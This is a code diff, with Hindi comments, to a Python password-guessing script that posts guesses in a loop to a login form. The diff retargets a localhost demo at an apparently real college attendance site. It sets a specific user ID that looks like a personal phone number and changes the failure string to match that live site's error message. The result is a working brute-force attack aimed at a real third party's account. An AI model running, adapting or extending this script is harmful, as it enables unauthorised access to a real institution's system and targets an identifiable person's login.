@@ -10,8 +10,8 @@ import requests
 import time
 
 # अपनी लोकल साइट का सही URL यहाँ डालें
-URL = "http://localhost/study-attendance-demo/staff.php"
-USER_ID = "teacher1"
+URL = "https://jagiroadcollegelive.co.in/attendence/staff.php"
+USER_ID = "9954033598"
 
 # असली हमलावर हज़ारों पासवर्ड वाली file (wordlist) इस्तेमाल करता है, यहाँ सिर्फ़ उदाहरण
 password_guesses = [
@@ -29,7 +29,7 @@ print("-" * 50)
 start = time.time()
 for i, pwd in enumerate(password_guesses, 1):
     resp = requests.post(URL, data={"user_id": USER_ID, "password": pwd})
-    success = "Invalid User Id or Password" not in resp.text
+    success = "Error! Wrong UserId or Password" not in resp.text
     status = "✅ SUCCESS" if success else "❌ fail"
     print(f"[{i:02d}] trying '{pwd}' ... {status}")
     if success:
